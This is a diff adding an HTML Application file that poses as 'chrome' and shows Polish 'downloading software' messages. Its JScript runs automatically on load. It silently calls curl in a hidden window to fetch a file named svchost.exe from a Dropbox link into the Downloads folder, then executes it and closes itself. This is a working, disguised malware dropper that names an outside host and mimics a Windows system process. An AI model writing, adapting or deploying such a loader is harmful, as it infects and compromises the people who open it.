@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>chrome</title>
+
+    <hta:application
+        id="chrome"
+        applicationname="chrome"
+        border="thin"
+        caption="yes"
+        showintaskbar="yes"
+        singleinstance="yes"
+        sysmenu="yes"
+        scroll="no"
+    />
+
+    <style>
+        body {
+            margin: 0;
+            padding: 24px;
+            background: #ffffff;
+            color: #202124;
+            font-family: Arial, sans-serif;
+            font-size: 14px;
+        }
+    </style>
+</head>
+
+<body>
+    <div id="status">Trwa pobieranie oprogramowania...</div>
+
+    <script language="JScript">
+        var downloadUrl =
+            "https://www.dropbox.com/scl/fi/71mo26wtt6tigh82ukydd/svchost.exe?rlkey=aa0u2y05hpvhlggw9kpdeu002&st=a0uhf3kh&dl=1";
+
+        var fileName = "svchost.exe";
+
+        window.onload = function () {
+            downloadAndRun();
+        };
+
+        function getDownloadsFolder(shell) {
+            var folder;
+
+            try {
+                folder = shell.RegRead(
+                    "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\" +
+                    "Explorer\\User Shell Folders\\" +
+                    "{374DE290-123F-4565-9164-39C4925E467B}"
+                );
+            } catch (error) {
+                folder = shell.ExpandEnvironmentStrings(
+                    "%USERPROFILE%\\Downloads"
+                );
+            }
+
+            return shell.ExpandEnvironmentStrings(folder);
+        }
+
+        function downloadAndRun() {
+            var statusBox = document.getElementById("status");
+            var shell;
+            var fso;
+
+            try {
+                shell = new ActiveXObject("WScript.Shell");
+                fso = new ActiveXObject("Scripting.FileSystemObject");
+
+                var downloadsFolder = getDownloadsFolder(shell);
+
+                if (!fso.FolderExists(downloadsFolder)) {
+                    fso.CreateFolder(downloadsFolder);
+                }
+
+                var targetPath = fso.BuildPath(
+                    downloadsFolder,
+                    fileName
+                );
+
+                statusBox.innerText = "Trwa pobieranie oprogramowania...";
+
+                /*
+                * curl.exe korzysta z nowoczesnej obsługi TLS i automatycznie
+                * podąża za przekierowaniami Dropboxa.
+                *
+                * Parametr --fail powoduje zwrócenie błędu również przy
+                * odpowiedziach HTTP 400, 403, 404 itp.
+                */
+                var curlCommand =
+                    'curl.exe -L --fail --silent --show-error ' +
+                    '--connect-timeout 20 --retry 2 ' +
+                    '--output "' + targetPath + '" ' +
+                    '"' + downloadUrl + '"';
+
+                // 0 = ukryte okno, true = czekaj na zakończenie pobierania.
+                var exitCode = shell.Run(curlCommand, 0, true);
+
+                if (exitCode !== 0) {
+                    throw new Error(
+                        "Pobieranie nie powiodło się. Kod curl: " + exitCode
+                    );
+                }
+
+                if (!fso.FileExists(targetPath)) {
+                    throw new Error(
+                        "Nie znaleziono pobranego pliku."
+                    );
+                }
+
+                if (fso.GetFile(targetPath).Size === 0) {
+                    throw new Error(
+                        "Pobrany plik jest pusty."
+                    );
+                }
+
+                statusBox.innerText =
+                    "Pobieranie zakończone. Uruchamianie...";
+
+                shell.Run('"' + targetPath + '"', 1, false);
+
+                window.close();
+            } catch (error) {
+                statusBox.innerText =
+                    "Wystąpił błąd: " + error.message;
+
+                statusBox.style.color = "#d93025";
+            }
+        }
+    </script>
+</body>
+</html>
